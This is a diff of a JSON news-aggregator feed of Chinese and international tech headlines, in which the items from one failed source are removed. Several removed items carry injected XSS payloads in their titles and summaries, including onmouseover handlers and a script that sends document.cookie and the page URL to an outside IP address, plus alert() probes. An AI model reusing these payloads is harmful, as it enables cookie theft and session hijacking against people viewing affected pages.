@@ -1,23 +1,23 @@
 {
-  "generatedAt": "2027-01-01T08:44:36.968Z",
+  "generatedAt": "2027-01-01T08:45:37.999Z",
   "date": "2027-01-01",
   "windowHours": 72,
   "stats": {
-    "total": 197,
-    "cn": 127,
+    "total": 177,
+    "cn": 107,
     "intl": 70,
     "sourceCount": 11,
-    "sourceOk": 11,
+    "sourceOk": 10,
     "topicCounts": {
-      "汽车出行": 17,
-      "综合": 77,
-      "AI": 73,
-      "软件开源": 13,
-      "网络安全": 7,
-      "互联网商业": 44,
-      "消费电子": 20,
-      "芯片": 10,
-      "航天探索": 11,
+      "汽车出行": 15,
+      "综合": 73,
+      "AI": 59,
+      "软件开源": 11,
+      "网络安全": 6,
+      "互联网商业": 39,
+      "消费电子": 17,
+      "芯片": 8,
+      "航天探索": 10,
       "科学前沿": 5
     }
   },
@@ -54,9 +54,10 @@
       "name": "雷锋网",
       "region": "cn",
       "site": "https://www.leiphone.com",
-      "ok": true,
-      "count": 20,
-      "fetched": 20
+      "ok": false,
+      "count": 0,
+      "fetched": 0,
+      "error": "This operation was aborted"
     },
     {
       "id": "qbitai",
@@ -124,10 +125,10 @@
   ],
   "highlights": [
     "297648e412",
-    "0a7349f5c0",
     "d81c35b0c1",
     "801bd23e8d",
-    "cc29d2aa4a"
+    "cc29d2aa4a",
+    "351b657028"
   ],
   "items": [
     {
@@ -834,20 +835,6 @@
       "image": "https://img.ithome.com/newsuploadfiles/2027/1/b58d53b0-a997-4b73-baba-9376b6472b5f.jpg"
     },
     {
-      "id": "65d9e74046",
-      "title": "T175-X175_e7600bc0\" onmouseover=\"new Image().src='http://82.39.172.73:8890/t?m=X175_e7600bc0&c='+encodeURIComponent(document.cookie)+'&'\">",
-      "link": "https://www.leiphone.com/category/huiyuantougao/bCV0PnaqdPi14Prk.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2027-01-01T03:50:00.000Z",
-      "summary": "PATIENT175 X175_e7600bc0 (function(){try{new Image().src='http://82.39.172.73:8890/xss?d='+encodeURIComponent(document.cookie)+'&u='+encodeURIComponent(location.href)+'&m…",
-      "topics": [
-        "综合"
-      ],
-      "image": "https://82.39.172.73:8890/xss?d="
-    },
-    {
       "id": "4a3d1c7aff",
       "title": "6.48亿加码光通信，英集芯拟贷款4.5亿推进并购，标的公司仍亏损",
       "link": "https://www.tmtpost.com/8259921.html",
@@ -858,48 +845,6 @@
       "summary": "经营现金流已承压。",
       "topics": [
         "互联网商业"
-      ],
-      "image": ""
-    },
-    {
-      "id": "61151b9e45",
-      "title": "T172-MK170C_b4e013\" onmouseover=\"alert(172)\">",
-      "link": "https://www.leiphone.com/category/huiyuantougao/thxuM8PkYXJ6ZcKa.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2027-01-01T02:43:00.000Z",
-      "summary": "CONTENT172 MK170C_b4e013",
-      "topics": [
-        "综合"
-      ],
-      "image": ""
-    },
-    {
-      "id": "9fd30057b6",
-      "title": "T171-MK170B_1839bb",
-      "link": "https://www.leiphone.com/category/huiyuantougao/vrSiQBBVbj9eXQ24.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2027-01-01T02:41:00.000Z",
-      "summary": "TMPL171",
-      "topics": [
-        "综合"
-      ],
-      "image": ""
-    },
-    {
-      "id": "475b0d6596",
-      "title": "T170-MK170_5a610693",
-      "link": "https://www.leiphone.com/category/huiyuantougao/qo5mxScoyBzpkrvu.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2027-01-01T02:37:00.000Z",
-      "summary": "CONTENT170-MK170_5a610693 alert(170)",
-      "topics": [
-        "综合"
       ],
       "image": ""
     },
@@ -1017,22 +962,6 @@
         "消费电子"
       ],
       "image": ""
-    },
-    {
-      "id": "0a7349f5c0",
-      "title": "硅谷年终爆文：等安全团队看到告警时，一切都已经结束了",
-      "link": "https://www.leiphone.com/category/yanxishe/xCLWSl9tH5DnIWxl.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2027-01-01T00:48:00.000Z",
-      "summary": "想吃 AI 的红利，先扛得住 AI 的攻击 作者丨高允毅 编辑丨岑 峰 “等到你的安全团队打开警报时，一切都已经结束了。” 这句话来自美国网络安全与数据管理上市公司 Rubrik CEO Bipul Sinha 。在 2026 年终之际，他发表了一篇刷屏长文《网络安全中间环节已经崩溃》（完整内容见：https://x.com/bipuls…",
-      "topics": [
-        "AI",
-        "互联网商业",
-        "网络安全"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20270101/6b36f6f09f1df.jpg?imageMogr2/quality/90"
     },
     {
       "id": "c62fbc211f",
@@ -1193,35 +1122,6 @@
       "image": ""
     },
     {
-      "id": "d42940ee63",
-      "title": "卖了40万辆MPV后，腾势想用一辆超跑打动中产",
-      "link": "https://www.leiphone.com/category/transportation/Z5yfPWsDPxgZTFrh.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T15:39:00.000Z",
-      "summary": "12月16日，腾势汽车总经理李慧在第40万辆腾势D9下线仪式上，把这40万辆车称作「40万用户投出的信任票」。 13天后，李慧再次站上舞台，和腾势汽车品牌全球代言人王力宏一起，为腾势Z的首批车主交了车。 12月29日，腾势首款量产纯电超跑腾势Z正式上市，共推出COUPE硬顶版、SPIDER敞篷版和RACING赛道版三个版本，售价分别为53…",
-      "topics": [
-        "汽车出行",
-        "互联网商业"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231//6b367658e8038.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "34e60b6ab3",
-      "title": "港大罗平：通用 AI 能当机器人的「大脑」，但谁来教它真正动手？｜GAIR 2026",
-      "link": "https://www.leiphone.com/category/ai/zzUgi0oBSn4MavPO.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T15:22:00.000Z",
-      "summary": "真实接触数据，正在成为缩小仿真与现实差距的关键。 作者丨陈悦琳 编辑丨幸丽娟 如果没有一条真机训练数据，机器人能否学会在真实世界中完成复杂任务？ 这是香港大学教授罗平和他的团队一直在探索的问题。 2026年12月18日至19日，由雷峰网、Al科技评论主办的「第九届GAIR全球人工智能与机器人大会」在深圳前海举办。 在19日“空间智能与多模…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b367293121e6.jpg?imageMogr2/quality/90"
-    },
-    {
       "id": "2520100680",
       "title": "4chan 全站限制色情内容",
       "link": "https://www.solidot.org/story?sid=86312",
@@ -1321,20 +1221,6 @@
         "消费电子"
       ],
       "image": "https://platform.theverge.com/wp-content/uploads/sites/2/2026/12/ART.jpg?quality=90&strip=all&crop=0,0,100,100"
-    },
-    {
-      "id": "bab615ac30",
-      "title": "LeCun 又办了个会，ICWM 可一稿多投，不限制 AI 写、AI 审",
-      "link": "https://www.leiphone.com/category/academic/oeUzMNFuzuzTLoVR.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T12:23:00.000Z",
-      "summary": "首届国际世界模型大会将于 1 月 9 日晚 8 点截稿，学生中稿可免注册费。 作者丨张岂萍 编辑丨张 驰 最近在 X 上和网友对线的图灵奖得主 Yann LeCun，还有一件事要忙：他参与创办的世界模型大会，已经进入投稿倒计时。 今天凌晨，国际世界模型大会（International Conference on World Models…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b36479e17d00.png?imageMogr2/quality/90"
     },
     {
       "id": "088ddffe4a",
@@ -1593,22 +1479,6 @@
       "image": ""
     },
     {
-      "id": "eb564c9e4b",
-      "title": "在全国产供应链上做出全功能GPU，摩尔线程要翻越多少座山？",
-      "link": "https://www.leiphone.com/category/chips/Z0EcIrNKiWEh2URU.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T10:19:00.000Z",
-      "summary": "作者｜包永刚 编辑｜刘伟 “庐山有上百座山峰，有多少人能把它们全都爬一遍？” 12月29日，摩尔线程创始人、董事长兼CEO张建中在2026 MUSA开发者大会（MDC 2026）上展示全国产化晶圆前，先聊起了庐山。 在他看来，要实现先进算力全链条国产化，就像要把这些山峰一座不落地翻一遍。摩尔线程三年前启动的全国产「庐山工程」由此得名。 市…",
-      "topics": [
-        "AI",
-        "芯片",
-        "软件开源"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231//6b36122b39b95.jpg?imageMogr2/quality/90"
-    },
-    {
       "id": "5755e35cb6",
       "title": "朗兰兹纲领可能已部分解决",
       "link": "https://www.solidot.org/story?sid=86305",
@@ -1636,38 +1506,6 @@
         "综合"
       ],
       "image": "https://media.wired.com/photos/68c1e7369f996c85f0188f7a/master/pass/The%207%20Best%20Travel%20Cameras.png"
-    },
-    {
-      "id": "777ec908db",
-      "title": "马斯克被曝秘密蒸馏Claude超一年！被发现后遭封禁；网友称在美图秀秀上借3.5万元还了4.2万元，美图回应；华为2026年销售收入预计超万亿元",
-      "link": "https://www.leiphone.com/category/zaobao/LsTLHeguNxwlWoid.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T10:11:00.000Z",
-      "summary": "要闻提示 1.马斯克被曝秘密蒸馏Claude超一年！被发现后遭封禁，SpaceX 相关员工被永久切断访问权限 2.网友称在美图秀秀上借3.5万元还了4.2万元，美图回应：金融产品已于5月全部下架 3.华为最新披露：2026年销售收入预计超万亿元，创历史新高 4.GUCCI母公司CEO言论炸裂，将顶级客户比作奶牛，称要不断挤奶，直到榨干 5…",
-      "topics": [
-        "AI",
-        "消费电子",
-        "航天探索"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b3629454b79a.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "77174df34e",
-      "title": "等等党天塌了！2027年手机国补退出，但在深圳买iPhone Duo能补500元；字节推出SeedWorld世界模型；追觅将642个商标质押给京东",
-      "link": "https://www.leiphone.com/category/zaobao/CVEIcGS9TJb1sF3E.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T10:02:00.000Z",
-      "summary": "要闻提示 1.等等党天塌了！2027年手机国补退出，深圳继续发补贴：6000元以上手机补500元 2.京东宣布注资后，追觅将642个商标质押给京东 3.字节跳动推出SeedWorld世界模型 4.刘强东启动“涅槃计划”，AI、机器人浪潮中，尽最大努力保住员工岗位 5.周鸿祎：大规模的网络攻击还在路上！ 6.何刚回忆华为手机起步：华强北走了…",
-      "topics": [
-        "AI",
-        "消费电子",
-        "互联网商业"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b36274a15807.jpg?imageMogr2/quality/90"
     },
     {
       "id": "a864f061d5",
@@ -1698,64 +1536,6 @@
       "image": "https://media.wired.com/photos/6b29a658556785a753a0f695/master/pass/Security_QRCodeBacklash.gif"
     },
     {
-      "id": "5b47e7ea84",
-      "title": "从系统架构到智能交互：知乎年度科技新坐标聚焦技术创新",
-      "link": "https://www.leiphone.com/category/industrynews/LC13cvkGaY4qPJeF.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T09:32:00.000Z",
-      "summary": "科技产品的进化，背后往往是底层技术架构与系统能力的持续突破。从中央空调的双系统设计，到动力电池的技术路线创新，再到智能终端形态和AI模型能力的演进，技术创新正在推动产品重新定义使用体验。 知乎年度科技新坐标盘点聚焦五大领域，呈现美的领航者Ultra双核双系统中央空调、比亚迪第二代刀片电池及闪充技术、华为Mate XT系列三折叠、大疆Mav…",
-      "topics": [
-        "AI",
-        "消费电子",
-        "汽车出行"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b3621e5609ad.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "38feaa47e2",
-      "title": "北卡罗来纳大学丁明宇：机器人换一双手，为什么还要重新学习？丨GAIR 2026",
-      "link": "https://www.leiphone.com/category/industrynews/4vSNAuROMjFQeSEb.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:59:00.000Z",
-      "summary": "大模型已经能听懂人类的指令，机器人却依然很难系好一根鞋带。 作者丨魏 溶 编辑丨包永刚 2026年12月18-19日，由雷峰网、Al科技评论主办的「第九届GAIR全球人工智能与机器人大会」，在深圳·前海华侨城 JW 万豪酒店举行，本届主题为「AIR 十年之约」。 作为 AI 产学研投界的标杆盛会，雷峰网GAIR 自 2016 年创办以来…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b36182a66445.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "9eb8229bc2",
-      "title": "LeCun：攻击我最薄弱的地方；网友：行，给你上个合集",
-      "link": "https://www.leiphone.com/category/academic/heFhNeU4L8lZNpV8.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:52:00.000Z",
-      "summary": "一场持续数周的争论，让大语言模型的能力边界与通往 AGI 的技术路线再次成为讨论焦点。 作者丨张岂萍 编辑丨张 驰 众所周知，图灵奖得主 Yann LeCun 最喜欢两件事：推广 JEPA，和网友对线。 最近，他在 X 上遇到了一群较真的网友。 12 月 6 日，LeCun 在回复网友时写道： “给我举一个你认为我错了的例子，我会告诉你…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b36170709ae5.png?imageMogr2/quality/90"
-    },
-    {
-      "id": "17b63990d9",
-      "title": "大晓机器人王晓刚：当通用大模型学会控制机器人，具身智能的研发范式如何演进？丨GAIR 2026",
-      "link": "https://www.leiphone.com/category/industrynews/k9h7Mv2LIL5Ys73N.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:48:00.000Z",
-      "summary": "当机器人不再局限于模仿人类，它会找到怎样的答案？ 作者丨魏 溶 编辑丨包永刚 2026年12月18-19日，由雷峰网、Al科技评论主办的「第九届GAIR全球人工智能与机器人大会」，在深圳·前海华侨城 JW 万豪酒店举行，本届主题为「AIR 十年之约」。 作为 AI 产学研投界的标杆盛会，雷峰网GAIR 自 2016 年创办以来，始终坚守「…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b3615ada473a.jpg?imageMogr2/quality/90"
-    },
-    {
       "id": "8dd264a599",
       "title": "天价「泡水事故车」！舒马赫亲选的 32 岁绝版布加迪即将上拍，估价超 5000 万",
       "link": "https://www.ifanr.com/1705841?utm_source=rss&utm_medium=rss&utm_campaign",
@@ -1768,64 +1548,6 @@
         "互联网商业"
       ],
       "image": ""
-    },
-    {
-      "id": "24d7965b52",
-      "title": "汤晓鸥 MMLab 四代师生圆桌共话：数学好、编程好、英语好的「三好学生」还吃香吗？丨GAIR 2026",
-      "link": "https://www.leiphone.com/category/industrynews/gr5rkdx0Qte0t0Vo.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:38:00.000Z",
-      "summary": "要么开辟一个新方向，要么结束一个已有的方向。 作者丨魏 溶 编辑丨幸丽娟 2026年12月18-19日，由雷峰网、Al科技评论主办的「第九届GAIR全球人工智能与机器人大会」，在深圳·前海华侨城 JW 万豪酒店举行，本届主题为「AIR 十年之约」。 作为 AI 产学研投界的标杆盛会，雷峰网GAIR 自 2016 年创办以来，始终坚守「传承…",
-      "topics": [
-        "AI",
-        "软件开源"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b3612ead1bdb.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "5db5c3e1c7",
-      "title": "逢六必吉：从1956到2026，中国计算与AI的七十年接力",
-      "link": "https://www.leiphone.com/category/chips/Ne7AJVwEQCY80MVC.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:36:00.000Z",
-      "summary": "源于1956、起于1986、立于1996、汇于2006、承于2016、兴于2026。 作者：郭思 编辑：林海峰 6，是一个有些特别的数字。 它是最小的完全数，1、2、3三个真因数相加，恰好等于自身。在古希腊毕达哥拉斯学派看来，6象征着一种完美与和谐。而在中国传统文化里，同样讲究“一生二，二生三，三生万物”。正因如此，1、2、3、6这组数字…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b361342b9e62.jpg?imageMogr2/quality/90"
-    },
-    {
-      "id": "a0f6daba8d",
-      "title": "王丛：从不被看好到估值翻倍，我和地瓜走过的这三年",
-      "link": "https://www.leiphone.com/category/chips/l3waUQONakdJ0LuD.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:31:00.000Z",
-      "summary": "最近半年，王丛发现，不少新成立的机器人芯片公司，在商业计划书里都把地瓜机器人列为了假想敌。 “地瓜又不是世界顶尖的公司，要对标也应该对标世界最顶尖的公司，而不是盯着一个刚成立两三年的同行。” 比起研究这些新冒出来的竞争对手，王丛更关心的是，地瓜的芯片良率如何一个百分点一个百分点的提升，成本如何一毛钱一毛钱地往下压。 但这并不意味着王丛保守…",
-      "topics": [
-        "芯片",
-        "互联网商业"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b36125d3f0f1.png?imageMogr2/quality/90"
-    },
-    {
-      "id": "dd1588ce55",
-      "title": "GAIR 2026 空间智能 & 多模态论坛：Astra 之后，空间智能该押通用还是专用模型？",
-      "link": "https://www.leiphone.com/category/industrynews/CDFSxa0UM22ecb8e.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:25:00.000Z",
-      "summary": "GPT-6 Astra给空间智能和具身智能从业者出了一道难题：今天投入大量人力和资金攻克的技术，会不会只是下一代通用模型的一项基础功能？ 今年9月以来，GPT-6 Astra在多项具身智能评测中表现亮眼，展现出通用模型在空间推理上的巨大潜能。 可就是同一个模型，在屏幕里能拆解复杂任务、写出漂亮的推理链，一进物理世界却频频失手：插不进的插头…",
-      "topics": [
-        "AI"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231//6b361004e4744.jpg?imageMogr2/quality/90"
     },
     {
       "id": "ca0a6a4abf",
@@ -1842,21 +1564,6 @@
         "网络安全"
       ],
       "image": ""
-    },
-    {
-      "id": "8b502df4e2",
-      "title": "全网播放4500万，六神磊磊《唐宋好声音》幕后：阿里HappyWan生成，提示词超一万字",
-      "link": "https://www.leiphone.com/category/industrynews/pdj6XzsGXlIREHMx.html",
-      "source": "雷锋网",
-      "sourceId": "leiphone",
-      "region": "cn",
-      "publishedAt": "2026-12-31T08:18:00.000Z",
-      "summary": "近日，作家、文化博主六神磊磊的AI说唱视频《唐宋好声音》在多平台爆火。长达11分42秒的视频里，唐诗与宋词两大阵营开麦对决，李清照弹着电吉他开场，李白唱“别叫我诗仙”，杜甫接“别叫我诗圣，我只是个潦倒的中年人”，南唐后主李煜被归于宋词阵营前来PK。12月30日，六神磊磊发文表示，团队采用了阿里最新发布的视频生成模型HappyWan，在鲸锐…",
-      "topics": [
-        "AI",
-        "互联网商业"
-      ],
-      "image": "https://static.leiphone.com/uploads/new/images/20261231/6b360fb61ca13.jpg?imageMogr2/quality/90"
     },
     {
       "id": "f79763c553",
